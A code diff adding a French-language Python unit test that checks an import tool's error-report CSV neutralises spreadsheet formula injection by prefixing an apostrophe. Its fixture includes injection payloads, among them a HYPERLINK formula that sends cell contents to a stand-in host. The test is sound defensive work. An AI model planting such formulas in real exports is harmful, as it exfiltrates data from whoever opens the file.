@@ -685,3 +685,38 @@ def test_xlsx_ligne_plus_longue_que_l_en_tete_rien_perdu() -> None:
 def test_en_tete_en_double_et_cellules_en_trop_deux_notes() -> None:
     example = read_example(DECL, b"a;a\n1;2;3\n")
     assert [n.payload()["code"] for n in example.notes] == ["header_renamed", "extra_cells"]
+
+
+def test_csv_des_erreurs_neutralise_les_formules() -> None:
+    """Ticket a76b22ef : une valeur importée qui commence par un caractère de formule sort
+    du CSV des erreurs écrite comme du texte (apostrophe) ; les autres sont inchangées."""
+    from ossie_studio.imports.engine import Example, Record, Transformed
+    from ossie_studio.imports.error_report import errors_csv
+
+    data = {
+        "cle": "=1+1",
+        "lien": '=HYPERLINK("https://example.com/?d="&A1;"Voir")',
+        "plus": "+1",
+        "moins": "-2",
+        "arobase": "@SUM(A1)",
+        "tab": "\tx",
+        "ordinaire": "Livre 1",
+        "egal": "a=b",
+    }
+    example = Example([Record(data, "ligne 2")], list(data))
+    done = Transformed([], errors=[{"where": "ligne 2", "message": "=cause", "field": ""}])
+    rows = list(
+        csv.reader(errors_csv(done, example).removeprefix("\ufeff").splitlines(), delimiter=";")
+    )
+    assert rows[1] == [
+        "2",
+        "'=cause",
+        "'=1+1",
+        '\'=HYPERLINK("https://example.com/?d="&A1;"Voir")',
+        "'+1",
+        "'-2",
+        "'@SUM(A1)",
+        "'\tx",
+        "Livre 1",
+        "a=b",
+    ]
